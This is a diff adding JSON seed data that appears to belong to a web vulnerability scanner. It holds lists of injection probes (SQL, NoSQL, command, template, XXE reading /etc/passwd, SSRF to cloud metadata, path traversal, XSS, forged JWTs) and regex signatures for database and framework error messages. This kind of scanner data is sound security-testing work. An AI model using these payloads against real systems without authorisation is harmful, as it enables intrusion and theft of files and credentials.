@@ -1,0 +1,205 @@
+{
+ "_note": "Hand-written seed data for the knowledge base. Payloads here are written from the syntax of the thing being probed; DBMS error signatures are written from the message text each engine emits. GPL tools that carry similar lists were used only to check coverage.",
+ "supplement": {
+  "crlf": [
+   "%0d%0aX-Injected: lowhunt",
+   "%0aX-Injected: lowhunt",
+   "\r\nX-Injected: lowhunt",
+   "%E5%98%8A%E5%98%8DX-Injected: lowhunt",
+   "%0d%0aSet-Cookie: lowhunt=1",
+   "foo%0d%0a%0d%0a<script>lowhunt</script>"
+  ],
+  "hpp": [
+   "&lowhunt=1",
+   "?lowhunt=1",
+   "[lowhunt]=1",
+   "%26lowhunt=1",
+   ";lowhunt=1"
+  ],
+  "mass": [
+   "is_admin=true",
+   "role=admin",
+   "verified=true",
+   "balance=999999"
+  ],
+  "redirect": [
+   "//lowhunt.example",
+   "https://lowhunt.example",
+   "/\\lowhunt.example",
+   "////lowhunt.example",
+   "https:/\\/lowhunt.example"
+  ],
+  "jwt": [
+   "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiJ9.",
+   "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsImV4cCI6OTk5OTk5OTk5OX0."
+  ],
+  "xxe": [
+   "<!DOCTYPE x [<!ENTITY e SYSTEM \"file:///etc/passwd\">]><x>&e;</x>",
+   "<!DOCTYPE x [<!ENTITY % p SYSTEM \"http://lowhunt.example/x.dtd\"> %p;]><x/>"
+  ],
+  "ssrf": [
+   "http://169.254.169.254/latest/meta-data/",
+   "http://127.0.0.1:22/",
+   "file:///etc/passwd",
+   "gopher://127.0.0.1:6379/_INFO",
+   "http://[::1]:80/"
+  ],
+  "lfi": [
+   "../../../../../../etc/passwd",
+   "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+   "....//....//....//....//etc/passwd",
+   "..\\..\\..\\..\\..\\windows\\win.ini",
+   "php://filter/convert.base64-encode/resource=index.php"
+  ],
+  "cmdi": [
+   ";id",
+   "|id",
+   "&&id",
+   "$(id)",
+   "`id`",
+   ";sleep 5",
+   "|ping -c 1 127.0.0.1"
+  ],
+  "sqli": [
+   "'",
+   "\"",
+   "' OR '1'='1",
+   "' AND '1'='2",
+   "1 AND SLEEP(5)",
+   "1' AND SLEEP(5)-- -",
+   "' UNION SELECT NULL-- -"
+  ],
+  "nosql": [
+   "{\"$ne\": null}",
+   "{\"$gt\": \"\"}",
+   "{\"$regex\": \".*\"}",
+   "{\"$where\": \"1==1\"}",
+   "[$ne]=1",
+   "{\"username\": {\"$ne\": null}, \"password\": {\"$ne\": null}}"
+  ],
+  "ssti": [
+   "{{7*7}}",
+   "${7*7}",
+   "#{7*7}",
+   "<%= 7*7 %>",
+   "{{7*'7'}}",
+   "{{config}}",
+   "{{self.__class__.__mro__}}"
+  ],
+  "xss": [
+   "<script>alert(1)</script>",
+   "\"><img src=x onerror=alert(1)>",
+   "'><svg onload=alert(1)>",
+   "javascript:alert(1)",
+   "<img src=x onerror=alert(1)>"
+  ],
+  "deser": [
+   "O:8:\"stdClass\":1:{s:1:\"a\";s:1:\"b\";}",
+   "rO:0:0;",
+   "ACED0005740001",
+   "gASVAAAAAAAA"
+  ],
+  "ldap": [
+   "*",
+   "*)(uid=*",
+   "*)(objectClass=*",
+   "admin)(&(1=1"
+  ],
+  "xpath": [
+   "' or '1'='1",
+   "' or 1=1 or '",
+   "count(//*)"
+  ]
+ },
+ "errors": {
+  "sql": {
+   "MySQL": [
+    "SQL syntax.*MySQL",
+    "Warning.*mysqli?_",
+    "MySqlException",
+    "check the manual that corresponds to your (MySQL|MariaDB)",
+    "You have an error in your SQL syntax",
+    "Unknown column .* in"
+   ],
+   "PostgreSQL": [
+    "PostgreSQL.*ERROR",
+    "pg_query\\(\\)",
+    "unterminated quoted string",
+    "ERROR:\\s+syntax error at or near",
+    "invalid input syntax for",
+    "column .* does not exist"
+   ],
+   "Microsoft SQL Server": [
+    "Microsoft OLE DB Provider for SQL Server",
+    "Unclosed quotation mark",
+    "SqlException",
+    "Incorrect syntax near",
+    "Invalid column name",
+    "Conversion failed when converting"
+   ],
+   "Oracle": [
+    "ORA-\\d{5}",
+    "Oracle error",
+    "quoted string not properly terminated",
+    "invalid identifier",
+    "ORA-00933"
+   ],
+   "SQLite": [
+    "SQLite/JDBCDriver",
+    "SQLite\\.Exception",
+    "sqlite3\\.(OperationalError|ProgrammingError)",
+    "no such column",
+    "unrecognized token",
+    "near \\\".*\\\": syntax error"
+   ],
+   "MongoDB": [
+    "MongoError",
+    "E11000 duplicate key",
+    "failed to parse"
+   ],
+   "ClickHouse": [
+    "ClickHouse.*Exception",
+    "Code: \\d+\\. DB::Exception"
+   ],
+   "CouchDB": [
+    "no_majority",
+    "bad_request"
+   ],
+   "Redis": [
+    "ERR wrong number of arguments",
+    "WRONGTYPE Operation"
+   ],
+   "Generic": [
+    "SQLSTATE\\[",
+    "ODBC SQL Server Driver",
+    "JDBC SQLException",
+    "syntax error at line \\d+",
+    "database error"
+   ]
+  },
+  "lfi": {
+   "passwd": "root:[x*]?:0:0:",
+   "shadow": "root:\\$\\d\\$",
+   "win.ini": "\\[fonts\\]|\\[extensions\\]|for 16-bit app support",
+   "hosts": "localhost\\s+localhost|127\\.0\\.0\\.1\\s+localhost"
+  },
+  "cmd": {
+   "unix": "uid=\\d+\\([a-z]+\\)|gid=\\d+\\(",
+   "windows": "Volume in drive|Directory of [A-Z]:\\\\"
+  },
+  "template": {
+   "Jinja2": "jinja2\\.exceptions|UndefinedError",
+   "Twig": "Twig_Error|Twig\\\\Error",
+   "Freemarker": "freemarker\\.core|FreeMarker template error",
+   "Velocity": "org\\.apache\\.velocity",
+   "Thymeleaf": "org\\.thymeleaf"
+  },
+  "framework": {
+   "Django": "DisallowedHost|django\\.core\\.exceptions",
+   "Spring": "Whitelabel Error Page|org\\.springframework",
+   "Laravel": "Whoops|Illuminate",
+   "Rails": "ActionController::|ActiveRecord::",
+   "ASP.NET": "Server Error in .* Application|System\\.Web\\."
+  }
+ }
+}
